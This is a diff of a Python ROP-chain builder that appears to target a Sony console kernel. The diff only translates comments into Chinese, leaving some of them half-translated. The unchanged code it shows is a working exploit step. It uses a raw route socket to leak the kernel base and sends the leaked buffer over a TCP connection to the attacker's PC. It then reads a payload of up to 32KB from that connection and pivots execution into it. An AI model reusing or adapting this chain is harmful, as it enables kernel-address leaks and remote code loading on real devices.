@@ -1,4 +1,4 @@
-"""KASLR leak: route socket trick to leak kernel base, then load payload."""
+"""KASLR 泄露：route socket trick to leak kernel base, then load payload."""
 from rop import *
 
 
@@ -9,12 +9,12 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest):
     payload_dest: where to read payload into (BUF+0x40000).
     Uses memcpy to load conn_fd into write/read fd slots.
     Shares the RTM write/read buffer to save space.
-    Must fit in 1280 bytes.
+    Must fit in 1280 字节.
     """
     r = Rop(N, LC, LK_base, base)
 
-    # ── Route socket via raw LK_SOCKET syscall ──
-    # LK_SOCKET(domain, type, proto) — 3 args only, no Sony wrapper
+    # ── Route socket 经 raw LK_SOCKET syscall ──
+    # LK_SOCKET(domain, type, proto) —— 仅 3 个参数，无 Sony 包装
     r.set_args(AF_ROUTE, SOCK_RAW, 0)
     r.call_lk('socket')
 
@@ -29,10 +29,10 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest):
     r.pop_rsi(0)
     r.call_lk('write')
 
-    # usleep(100ms) — let kernel process the route lookup
+    # usleep(100ms) —— 等待内核处理路由查询
     r.sleep(100000)
 
-    # read(route_fd, rtm_buf, 0x1EF) — same buffer
+    # read(route_fd, rtm_buf, 0x1EF) —— 同一缓冲区
     t_r = r.target()
     r.pop_rdi(0)
     r.pop_rdx(0x1EF)
@@ -48,7 +48,7 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest):
     r.call_n(N_SENDNOTIF)
 
     # ── memcpy conn_fd → tcp_write fd slot ──
-    r.nop()  # align memcpy to even index
+    r.nop()  # 将 memcpy 对齐到偶数索引
     mcpy1_dst = r.pos() + 8
     r.set_args(0, conn_fd_addr, 8)
     r.call_n(N_PLT_MEMCPY)
@@ -59,7 +59,7 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest):
     r.set_args(0, conn_fd_addr, 8)
     r.call_n(N_PLT_MEMCPY)
 
-    # ── write(conn_fd, rtm_buf, 0x1EF) → send full leak buffer to PC ──
+    # ── write(conn_fd, rtm_buf, 0x1EF) → 将完整泄露缓冲区发送给电脑 ──
     tcp_w_fd = r.target()
     r.pop_rdi(0)              # fd (patched by memcpy1)
     r.pop_rdx(0x1EF)
@@ -67,7 +67,7 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest):
     r.pop_rsi(0)              # → rtm_buf (leaked data)
     r.call_lk('write')
 
-    # ── usleep(5s) → ensure TCP delivers full payload ──
+    # ── usleep(5s) → 确保 TCP 完整送达载荷 ──
     r.sleep(5000000)
 
     # ── read(conn_fd, payload_dest, 0x8000) → payload (up to 32KB) ──
@@ -84,7 +84,7 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest):
     r.pop_rdi(0)
     r.pivot()
 
-    # ── Patch memcpy destinations ──
+    # ── 修补 memcpy 目标地址 ──
     r.set(mcpy1_dst, r.addr(tcp_w_fd))
     r.set(mcpy2_dst, r.addr(tcp_r_fd))
 
@@ -92,7 +92,7 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest):
     rtm_off = r.place(build_rtm_get())
     msg1_off = r.place(b'KASLR OK\x00')
 
-    # Patch data references
+    # 修补数据引用
     r.set(rsi_w, r.addr(rtm_off))
     r.set(rsi_r, r.addr(rtm_off))
     r.set(rsi_send, r.addr(rtm_off))
@@ -100,4 +100,4 @@ def build_kaslr_leak(N, LC, LK_base, base, conn_fd_addr, payload_dest):
     r.set(rsi_recv, payload_dest)
     r.set(pivot_base, payload_dest)
 
-    return r.build(auto_ending=False)  # pivots to payload chain
+    return r.build(auto_ending=False)  # 跳转到载荷链
